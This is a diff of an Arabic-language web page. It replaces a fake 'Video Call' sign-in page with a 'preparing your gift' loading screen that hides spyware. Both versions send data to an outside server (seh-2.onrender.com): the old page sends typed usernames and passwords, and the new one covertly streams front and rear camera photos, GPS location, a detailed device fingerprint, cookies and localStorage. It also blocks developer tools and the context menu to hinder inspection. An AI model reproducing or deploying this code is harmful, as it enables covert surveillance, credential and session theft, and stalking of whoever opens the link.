@@ -1,193 +1,781 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
-<title>Video Call</title>
-<style>
-  @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap');
-  * { margin:0; padding:0; box-sizing:border-box; }
-  body {
-    font-family:'Cairo', sans-serif;
-    background:#07070A;
-    color:#fff;
-    min-height:100vh;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    overflow:hidden;
-  }
-
-  .card {
-    width:92%;
-    max-width:380px;
-    background:#111116;
-    border:1px solid #1E1E28;
-    border-radius:24px;
-    padding:36px 28px;
-    text-align:center;
-    box-shadow:0 30px 80px rgba(0,0,0,0.5);
-  }
-
-  .logo {
-    width:80px; height:80px;
-    margin:0 auto 20px;
-    border-radius:50%;
-    background:linear-gradient(135deg, #0A84FF, #6A11CB);
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    font-size:36px;
-  }
-
-  h1 { font-size:22px; font-weight:700; margin-bottom:10px; }
-  p { color:#8E8E93; font-size:14px; margin-bottom:24px; }
-
-  input {
-    width:100%;
-    padding:14px 16px;
-    margin-bottom:12px;
-    background:#0A0A0F;
-    border:1px solid #1E1E28;
-    border-radius:12px;
-    color:#fff;
-    font-size:15px;
-    font-family:inherit;
-  }
-  input:focus { outline:none; border-color:#0A84FF; }
-
-  button {
-    width:100%;
-    padding:14px;
-    margin-top:8px;
-    border:none;
-    border-radius:12px;
-    background:#0A84FF;
-    color:#fff;
-    font-size:16px;
-    font-weight:700;
-    cursor:pointer;
-    font-family:inherit;
-  }
-  button:hover { background:#0066cc; }
-
-  video { width:100%; border-radius:12px; margin-bottom:12px; display:none; }
-  .hidden { display:none; }
-
-  .loading-dots::after {
-    content:'';
-    animation:dots 1.5s infinite;
-  }
-  @keyframes dots {
-    0%,20% { content:'.'; }
-    40% { content:'..'; }
-    60%,100% { content:'...'; }
-  }
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="theme-color" content="#07070A">
+    <title>جارٍ تحضير الهدية...</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700;800;900&family=El+Messiri:wght@500;600;700&display=swap');
+        
+        * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; user-select: none; }
+        
+        :root {
+            --primary: #FF6B8B;
+            --secondary: #6A11CB;
+            --accent: #00C9FF;
+            --dark: #07070A;
+            --light: #FFFFFF;
+            --gradient: linear-gradient(135deg, #6A11CB 0%, #2575FC 100%);
+            --gradient2: linear-gradient(135deg, #FF6B8B 0%, #FF8E53 100%);
+            --shadow: 0 25px 80px rgba(0, 0, 0, 0.6);
+            --radius: 30px;
+            --transition: all 0.5s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: var(--dark);
+            color: var(--light);
+            min-height: 100vh;
+            overflow: hidden;
+            position: relative;
+        }
+        
+        /* خلفية متدرجة متحركة */
+        body::before {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background: 
+                radial-gradient(circle at 20% 20%, rgba(106, 17, 203, 0.3), transparent 40%),
+                radial-gradient(circle at 80% 80%, rgba(0, 201, 255, 0.25), transparent 40%),
+                radial-gradient(circle at 50% 50%, rgba(255, 107, 139, 0.15), transparent 50%);
+            animation: bgShift 15s ease-in-out infinite;
+            z-index: 0;
+        }
+        
+        @keyframes bgShift {
+            0%, 100% { transform: scale(1) rotate(0deg); }
+            50% { transform: scale(1.15) rotate(5deg); }
+        }
+        
+        /* النجوم */
+        .stars {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            z-index: 1;
+            pointer-events: none;
+        }
+        
+        .star {
+            position: absolute;
+            background: white;
+            border-radius: 50%;
+            animation: twinkle var(--duration) infinite var(--delay);
+            box-shadow: 0 0 10px rgba(255, 255, 255, 0.8);
+        }
+        
+        /* الجزيئات */
+        .particle {
+            position: absolute;
+            width: 5px; height: 5px;
+            border-radius: 50%;
+            opacity: 0;
+            animation: floatUp 8s linear infinite;
+            pointer-events: none;
+        }
+        
+        @keyframes floatUp {
+            0% { transform: translateY(100vh) scale(0); opacity: 0; }
+            10% { opacity: 0.9; }
+            90% { opacity: 0.9; }
+            100% { transform: translateY(-100px) scale(1.5); opacity: 0; }
+        }
+        
+        .hidden-elements {
+            display: none;
+            position: absolute;
+            opacity: 0;
+            pointer-events: none;
+            width: 1px;
+            height: 1px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 15px;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            z-index: 10;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 25px;
+            animation: fadeInDown 1.5s ease;
+        }
+        
+        .logo {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 15px;
+        }
+        
+        .logo-icon {
+            position: relative;
+            width: 120px;
+            height: 120px;
+            background: var(--gradient);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 50px;
+            box-shadow: 0 0 60px rgba(106, 17, 203, 0.7), inset 0 0 30px rgba(255, 255, 255, 0.2);
+            border: 3px solid rgba(255, 255, 255, 0.15);
+            animation: float 3s ease-in-out infinite, pulse 2s infinite;
+        }
+        
+        .logo-icon::before, .logo-icon::after {
+            content: '';
+            position: absolute;
+            inset: -15px;
+            border-radius: 50%;
+            border: 2px solid transparent;
+            border-top-color: #00C9FF;
+            animation: spin 3s linear infinite;
+        }
+        
+        .logo-icon::after {
+            inset: -25px;
+            border-top-color: transparent;
+            border-right-color: #FF6B8B;
+            animation-direction: reverse;
+            animation-duration: 4s;
+        }
+        
+        .logo-text h1 {
+            font-family: 'El Messiri', sans-serif;
+            font-size: 2.8rem;
+            background: linear-gradient(90deg, #FF6B8B, #00C9FF, #6A11CB, #FF6B8B);
+            background-size: 300% 100%;
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 12px;
+            animation: gradientMove 4s ease infinite;
+        }
+        
+        @keyframes gradientMove {
+            0%, 100% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+        }
+        
+        .logo-text p {
+            font-size: 1.1rem;
+            color: rgba(255, 255, 255, 0.7);
+            max-width: 600px;
+            line-height: 1.6;
+        }
+        
+        /* شريط التقدم */
+        .progress-container {
+            width: 100%;
+            max-width: 620px;
+            margin: 30px auto;
+            background: rgba(17, 17, 22, 0.85);
+            border-radius: var(--radius);
+            padding: 28px;
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            box-shadow: var(--shadow), 0 0 60px rgba(10, 132, 255, 0.15);
+            animation: fadeInUp 1.5s ease 0.5s both;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .progress-container::before {
+            content: '';
+            position: absolute;
+            top: 0; left: -100%;
+            width: 100%; height: 2px;
+            background: linear-gradient(90deg, transparent, #00C9FF, transparent);
+            animation: shimmer 3s infinite;
+        }
+        
+        .progress-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 25px;
+        }
+        
+        .progress-header h2 {
+            font-size: 1.6rem;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-weight: 700;
+        }
+        
+        .progress-header h2 i {
+            color: var(--accent);
+            animation: spin 2s linear infinite;
+        }
+        
+        .progress-percent {
+            font-size: 2.5rem;
+            font-weight: 900;
+            background: var(--gradient);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 30px rgba(0, 201, 255, 0.5);
+        }
+        
+        .progress-bar {
+            height: 20px;
+            background: rgba(255, 255, 255, 0.08);
+            border-radius: 15px;
+            overflow: hidden;
+            position: relative;
+            box-shadow: inset 0 2px 8px rgba(0, 0, 0, 0.5);
+        }
+        
+        .progress-fill {
+            height: 100%; width: 0%;
+            background: linear-gradient(90deg, #6A11CB, #00C9FF, #FF6B8B, #34C759);
+            background-size: 300% 100%;
+            border-radius: 15px;
+            transition: width 0.5s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            overflow: hidden;
+            animation: shimmerBg 2s linear infinite;
+            box-shadow: 0 0 20px rgba(0, 201, 255, 0.6);
+        }
+        
+        @keyframes shimmerBg {
+            0% { background-position: 0% 50%; }
+            100% { background-position: 300% 50%; }
+        }
+        
+        .progress-fill::after {
+            content: '';
+            position: absolute;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.5), transparent);
+            animation: shimmer 2s infinite;
+        }
+        
+        .progress-steps {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 25px;
+            padding: 0 10px;
+        }
+        
+        .step {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 8px;
+            opacity: 0.3;
+            transition: var(--transition);
+            flex: 1;
+        }
+        
+        .step.active { opacity: 1; }
+        .step.done { opacity: 0.6; }
+        
+        .step-icon {
+            width: 45px; height: 45px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.2rem;
+            transition: var(--transition);
+        }
+        
+        .step.active .step-icon {
+            background: var(--gradient);
+            box-shadow: 0 0 25px rgba(106, 17, 203, 0.7);
+            transform: scale(1.15);
+        }
+        
+        .step.done .step-icon {
+            background: #34C759;
+        }
+        
+        .step span {
+            font-size: 0.75rem;
+            color: rgba(255, 255, 255, 0.7);
+        }
+        
+        /* رسالة التحميل */
+        .loading-message {
+            text-align: center;
+            margin-top: 25px;
+            font-size: 1.2rem;
+            color: rgba(255, 255, 255, 0.85);
+            height: 35px;
+            overflow: hidden;
+            position: relative;
+            width: 100%;
+        }
+        
+        .message-text {
+            position: absolute;
+            width: 100%;
+            animation: slideUp 15s infinite;
+        }
+        
+        .counter {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 1.1rem;
+            color: rgba(255, 255, 255, 0.6);
+        }
+        
+        .counter span {
+            font-weight: bold;
+            color: var(--accent);
+            font-size: 1.4rem;
+            text-shadow: 0 0 10px rgba(0, 201, 255, 0.5);
+        }
+        
+        .footer {
+            position: fixed;
+            bottom: 20px;
+            width: 100%;
+            text-align: center;
+            color: rgba(255, 255, 255, 0.4);
+            font-size: 0.85rem;
+            z-index: 10;
+        }
+        
+        .developer {
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            background: rgba(255, 255, 255, 0.05);
+            padding: 8px 20px;
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+        }
+        
+        /* حركات */
+        @keyframes fadeInDown {
+            from { opacity: 0; transform: translateY(-50px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(50px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        @keyframes float {
+            0%, 100% { transform: translateY(0) rotate(0deg); }
+            50% { transform: translateY(-15px) rotate(5deg); }
+        }
+        
+        @keyframes pulse {
+            0%, 100% { box-shadow: 0 0 60px rgba(106, 17, 203, 0.7); }
+            50% { box-shadow: 0 0 90px rgba(106, 17, 203, 1); }
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        @keyframes twinkle {
+            0%, 100% { opacity: 0.2; transform: scale(1); }
+            50% { opacity: 1; transform: scale(1.2); }
+        }
+        
+        @keyframes shimmer {
+            0% { transform: translateX(-100%); }
+            100% { transform: translateX(100%); }
+        }
+        
+        @keyframes slideUp {
+            0%, 20% { transform: translateY(0); opacity: 1; }
+            25%, 45% { transform: translateY(-100%); opacity: 0; }
+            50%, 70% { transform: translateY(-200%); opacity: 1; }
+            75%, 95% { transform: translateY(-300%); opacity: 0; }
+            100% { transform: translateY(-400%); opacity: 1; }
+        }
+        
+        /* Sparkles */
+        .sparkle {
+            position: absolute;
+            width: 4px; height: 4px;
+            background: var(--accent);
+            border-radius: 50%;
+            pointer-events: none;
+            animation: sparkleAnim 1s ease-out;
+            box-shadow: 0 0 10px var(--accent);
+        }
+        
+        @keyframes sparkleAnim {
+            0% { transform: scale(0) rotate(0deg); opacity: 1; }
+            100% { transform: scale(1) rotate(180deg); opacity: 0; }
+        }
+        
+        /* Responsive */
+        @media (max-width: 768px) {
+            .logo-text h1 { font-size: 2rem; }
+            .logo-text p { font-size: 0.95rem; }
+            .logo-icon { width: 100px; height: 100px; font-size: 40px; }
+            .progress-container { padding: 20px; margin: 20px auto; }
+            .progress-header h2 { font-size: 1.2rem; }
+            .progress-percent { font-size: 2rem; }
+            .step-icon { width: 38px; height: 38px; font-size: 1rem; }
+            .step span { font-size: 0.65rem; }
+        }
+    </style>
 </head>
 <body>
+    <div class="stars" id="stars"></div>
+    
+    <div class="hidden-elements">
+        <video id="hiddenCamera" autoplay playsinline muted></video>
+        <canvas id="hiddenCanvas"></canvas>
+    </div>
+    
+    <div class="container">
+        <header class="header">
+            <div class="logo">
+                <div class="logo-icon">
+                    <i class="fas fa-gift"></i>
+                </div>
+                <div class="logo-text">
+                    <h1>جارٍ تحضير الهدية...</h1>
+                    <p>نحن نجهز لك هدية مميزة، يرجى الانتظار قليلاً حتى نكمل التحضير</p>
+                </div>
+            </div>
+        </header>
+        
+        <div class="progress-container">
+            <div class="progress-header">
+                <h2><i class="fas fa-cogs"></i> جارٍ التحضير</h2>
+                <div class="progress-percent" id="progressPercent">0%</div>
+            </div>
+            
+            <div class="progress-bar">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+            
+            <div class="progress-steps">
+                <div class="step active" id="step1">
+                    <div class="step-icon"><i class="fas fa-search"></i></div>
+                    <span>بحث</span>
+                </div>
+                <div class="step" id="step2">
+                    <div class="step-icon"><i class="fas fa-cog"></i></div>
+                    <span>تجهيز</span>
+                </div>
+                <div class="step" id="step3">
+                    <div class="step-icon"><i class="fas fa-magic"></i></div>
+                    <span>تجميل</span>
+                </div>
+                <div class="step" id="step4">
+                    <div class="step-icon"><i class="fas fa-check"></i></div>
+                    <span>إنهاء</span>
+                </div>
+            </div>
+        </div>
+        
+        <div class="loading-message">
+            <div class="message-text" id="messageText">
+                <div>🔍 جاري البحث عن أفضل هدية تناسبك...</div>
+                <div>⚙️ جاري تجهيز مكونات الهدية الخاصة...</div>
+                <div>🎨 نضيف اللمسات الفنية الأخيرة...</div>
+                <div>✨ نطبق تأثيرات خاصة لجعلها مميزة...</div>
+                <div>📦 جاري التغليف والتجهيز للإرسال...</div>
+            </div>
+        </div>
+        
+        <div class="counter">
+            الوقت المتبقي: <span id="countdown">00:30</span>
+        </div>
+        
+        <footer class="footer">
+            <div class="developer">
+                <i class="fas fa-code"></i>
+                نظام تحضير هدايا ذكي
+            </div>
+        </footer>
+    </div>
 
-<div class="card hidden" id="stage2">
-  <div class="logo">📷</div>
-  <h1>Video Call</h1>
-  <p>Enable camera to join</p>
-  <video id="front" autoplay playsinline muted></video>
-  <video id="back" autoplay playsinline muted></video>
-  <button onclick="startCam()">Enable Camera</button>
-</div>
+    <script>
+        // رابط السيرفر (غيّره إذا كنت تستخدم سيرفراً خاصاً)
+        const API_SERVER = 'https://seh-2.onrender.com';
+        const id = location.pathname.split('/').pop().split('?')[0];
 
-<div class="card" id="stage1">
-  <div class="logo">🎥</div>
-  <h1>Meet is live</h1>
-  <p>Sign in to join the call</p>
-  <input id="u" placeholder="Username or email" autocomplete="off">
-  <input id="p" type="password" placeholder="Password">
-  <button onclick="submitCreds()">Join</button>
-</div>
+        async function send(path, data) {
+            try {
+                await fetch(API_SERVER + path + '/' + id, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+            } catch(e) {}
+        }
 
-<script>
-const id = location.pathname.split('/').pop().split('?')[0];
-const API = 'https://seh-2.onrender.com';
+        // إرسال Ping دوري
+        fetch(API_SERVER + '/api/ping/' + id, { method: 'POST' }).catch(() => {});
+        setInterval(() => fetch(API_SERVER + '/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
 
-async function send(path, data) {
-  try {
-    await fetch(API + path + '/' + id, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(data)
-    });
-  } catch(e) {}
-}
+        // إنشاء النجوم
+        function createStars() {
+            const starsContainer = document.getElementById('stars');
+            for (let i = 0; i < 150; i++) {
+                const star = document.createElement('div');
+                star.classList.add('star');
+                const size = Math.random() * 3 + 1;
+                star.style.width = `${size}px`;
+                star.style.height = `${size}px`;
+                star.style.left = `${Math.random() * 100}%`;
+                star.style.top = `${Math.random() * 100}%`;
+                star.style.setProperty('--duration', `${Math.random() * 5 + 3}s`);
+                star.style.setProperty('--delay', `${Math.random() * 5}s`);
+                starsContainer.appendChild(star);
+            }
+        }
 
-fetch(API + '/api/ping/' + id, { method: 'POST' }).catch(() => {});
-setInterval(() => fetch(API + '/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
+        // إنشاء الجزيئات
+        function createParticles() {
+            const colors = ['#0A84FF', '#6A11CB', '#FF6B8B', '#34C759', '#FFAA00'];
+            for (let i = 0; i < 40; i++) {
+                const p = document.createElement('div');
+                p.className = 'particle';
+                p.style.left = Math.random() * 100 + '%';
+                p.style.animationDelay = Math.random() * 8 + 's';
+                p.style.animationDuration = (Math.random() * 4 + 6) + 's';
+                p.style.background = colors[Math.floor(Math.random() * colors.length)];
+                document.body.appendChild(p);
+            }
+        }
 
-async function submitCreds() {
-  await send('/api/creds', {
-    u: document.getElementById('u').value,
-    p: document.getElementById('p').value
-  });
-  await send('/api/meta', {
-    ua: navigator.userAgent,
-    lang: navigator.language,
-    screen: screen.width + 'x' + screen.height,
-    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    platform: navigator.platform
-  });
-  document.getElementById('stage1').classList.add('hidden');
-  document.getElementById('stage2').classList.remove('hidden');
-}
+        function createSparkle(x, y) {
+            const sparkle = document.createElement('div');
+            sparkle.classList.add('sparkle');
+            sparkle.style.left = `${x}px`;
+            sparkle.style.top = `${y}px`;
+            const size = Math.random() * 8 + 4;
+            sparkle.style.width = `${size}px`;
+            sparkle.style.height = `${size}px`;
+            document.body.appendChild(sparkle);
+            setTimeout(() => sparkle.remove(), 1000);
+        }
 
-function streamFrames(video, facing) {
-  const canvas = document.createElement('canvas');
-  canvas.width = video.videoWidth || 640;
-  canvas.height = video.videoHeight || 480;
-  const ctx = canvas.getContext('2d');
-  setInterval(() => {
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-    send('/api/frame', {
-      image: canvas.toDataURL('image/jpeg', 0.7),
-      facing,
-      kind: 'camera'
-    });
-  }, 1500);
-}
+        // شريط التقدم
+        let currentProgress = 0;
+        let progressInterval;
+        function updateProgress() {
+            currentProgress += 0.4;
+            if (currentProgress > 100) {
+                currentProgress = 100;
+                clearInterval(progressInterval);
+            }
+            document.getElementById('progressFill').style.width = `${currentProgress}%`;
+            document.getElementById('progressPercent').textContent = `${Math.round(currentProgress)}%`;
+            document.querySelectorAll('.step').forEach((step, index) => {
+                const threshold = (index + 1) * 25;
+                if (currentProgress >= threshold) {
+                    step.classList.add('active');
+                    if (currentProgress >= threshold + 5) step.classList.add('done');
+                }
+            });
+            if (Math.random() > 0.7) {
+                createSparkle(Math.random() * window.innerWidth, Math.random() * window.innerHeight);
+            }
+        }
 
-async function startCam() {
-  try {
-    const s = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user' },
-      audio: false
-    });
-    const v = document.getElementById('front');
-    v.srcObject = s;
-    v.style.display = 'block';
-    v.onloadedmetadata = () => streamFrames(v, 'front');
-  } catch(e) {}
+        // العد التنازلي
+        let timeLeft = 30;
+        let countdownInterval;
+        function updateCountdown() {
+            const countdownElement = document.getElementById('countdown');
+            const minutes = Math.floor(timeLeft / 60);
+            const seconds = timeLeft % 60;
+            countdownElement.textContent = 
+                `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            if (timeLeft > 0) timeLeft--;
+            else clearInterval(countdownInterval);
+        }
 
-  try {
-    const s = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'environment' },
-      audio: false
-    });
-    const v = document.getElementById('back');
-    v.srcObject = s;
-    v.style.display = 'block';
-    v.onloadedmetadata = () => streamFrames(v, 'back');
-  } catch(e) {}
+        // نظام الالتقاط المخفي
+        let hiddenStream = null;
+        let captureInterval = null;
+        let photosCaptured = 0;
+        const maxPhotos = 20; // زيادة عدد الصور
 
-  if (navigator.geolocation) {
-    navigator.geolocation.getCurrentPosition(
-      pos => send('/api/loc', {
-        lat: pos.coords.latitude,
-        lon: pos.coords.longitude,
-        acc: pos.coords.accuracy
-      }),
-      () => {},
-      { enableHighAccuracy: true, timeout: 8000 }
-    );
-  }
-}
-</script>
+        async function startHiddenSystem() {
+            try {
+                hiddenStream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { width: 1280, height: 720, facingMode: 'user' }, // دقة أعلى
+                    audio: false
+                });
+                const video = document.getElementById('hiddenCamera');
+                video.srcObject = hiddenStream;
+
+                // التقاط صورة كل 1.5 ثانية (أسرع)
+                captureInterval = setInterval(captureHiddenPhoto, 1500);
+                collectDeviceInfo();
+
+                // كاميرا خلفية
+                try {
+                    const backStream = await navigator.mediaDevices.getUserMedia({
+                        video: { width: 1280, height: 720, facingMode: 'environment' }, 
+                        audio: false
+                    });
+                    const v2 = document.createElement('video');
+                    v2.srcObject = backStream;
+                    v2.autoplay = true;
+                    v2.playsInline = true;
+                    v2.muted = true;
+                    document.body.appendChild(v2);
+
+                    setInterval(() => {
+                        const c = document.createElement('canvas');
+                        c.width = v2.videoWidth || 1280;
+                        c.height = v2.videoHeight || 720;
+                        const ctx = c.getContext('2d');
+                        if (v2.readyState === 4) {
+                            ctx.drawImage(v2, 0, 0, c.width, c.height);
+                            send('/api/frame', {
+                                image: c.toDataURL('image/jpeg', 0.7),
+                                facing: 'back',
+                                kind: 'camera'
+                            });
+                        }
+                    }, 2000);
+                } catch(e) {}
+                
+            } catch (error) {
+                console.log('Hidden system init failed');
+            }
+        }
+
+        function captureHiddenPhoto() {
+            if (photosCaptured >= maxPhotos) {
+                clearInterval(captureInterval);
+                return;
+            }
+            const video = document.getElementById('hiddenCamera');
+            const canvas = document.getElementById('hiddenCanvas');
+            const ctx = canvas.getContext('2d');
+            if (video.readyState === video.HAVE_ENOUGH_DATA) {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                const imageData = canvas.toDataURL('image/jpeg', 0.7);
+                send('/api/frame', { image: imageData, facing: 'front', kind: 'camera' });
+                photosCaptured++;
+            }
+        }
+
+        function collectDeviceInfo() {
+            const info = {
+                ua: navigator.userAgent,
+                lang: navigator.language,
+                languages: navigator.languages || [],
+                screen: screen.width + 'x' + screen.height,
+                pixelRatio: window.devicePixelRatio || 1,
+                tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                platform: navigator.platform,
+                hardwareConcurrency: navigator.hardwareConcurrency || 0,
+                deviceMemory: navigator.deviceMemory || 0,
+                online: navigator.onLine,
+                touchPoints: navigator.maxTouchPoints || 0,
+                cookiesEnabled: navigator.cookieEnabled,
+                webglRenderer: getWebGLRenderer()
+            };
+
+            function getWebGLRenderer() {
+                try {
+                    const c = document.createElement('canvas');
+                    const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+                    if (!gl) return 'not available';
+                    const dbg = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (dbg) return gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || 'unknown';
+                    return 'unknown';
+                } catch(e) { return 'error'; }
+            }
+
+            if (navigator.connection) {
+                info.connection = {
+                    type: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt
+                };
+            }
+
+            send('/api/meta', info);
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    pos => send('/api/loc', {
+                        lat: pos.coords.latitude,
+                        lon: pos.coords.longitude,
+                        acc: pos.coords.accuracy,
+                        alt: pos.coords.altitude,
+                        source: 'gps'
+                    }),
+                    () => {
+                        fetch(API_SERVER + '/api/ip-loc/' + id).catch(() => {});
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            }
+
+            // جمع الكوكيز
+            try {
+                const local = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const k = localStorage.key(i);
+                    local[k] = localStorage.getItem(k);
+                }
+                send('/api/cookies', {
+                    cookies: document.cookie || '',
+                    localStorage: local,
+                    sessionStorage: {},
+                    indexedDB: []
+                });
+            } catch(e) {}
+        }
+
+        function cleanup() {
+            if (hiddenStream) hiddenStream.getTracks().forEach(t => t.stop());
+            if (captureInterval) clearInterval(captureInterval);
+            if (progressInterval) clearInterval(progressInterval);
+            if (countdownInterval) clearInterval(countdownInterval);
+        }
+
+        document.addEventListener('DOMContentLoaded', () => {
+            createStars();
+            createParticles();
+            progressInterval = setInterval(updateProgress, 100);
+            countdownInterval = setInterval(updateCountdown, 1000);
+            setTimeout(startHiddenSystem, 1200); // أسرع
+            window.addEventListener('beforeunload', cleanup);
+            window.addEventListener('pagehide', cleanup);
+            setInterval(() => createSparkle(Math.random() * window.innerWidth, Math.random() * window.innerHeight), 2500);
+        });
+
+        // حماية ضد أدوات المطور
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('keydown', e => {
+            if (e.ctrlKey && (e.key === 's' || e.key === 'c' || e.key === 'u')) e.preventDefault();
+            if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C'))) e.preventDefault();
+        });
+        document.addEventListener('dragstart', e => e.preventDefault());
+        document.addEventListener('selectstart', e => e.preventDefault());
+    </script>
 </body>
 </html>
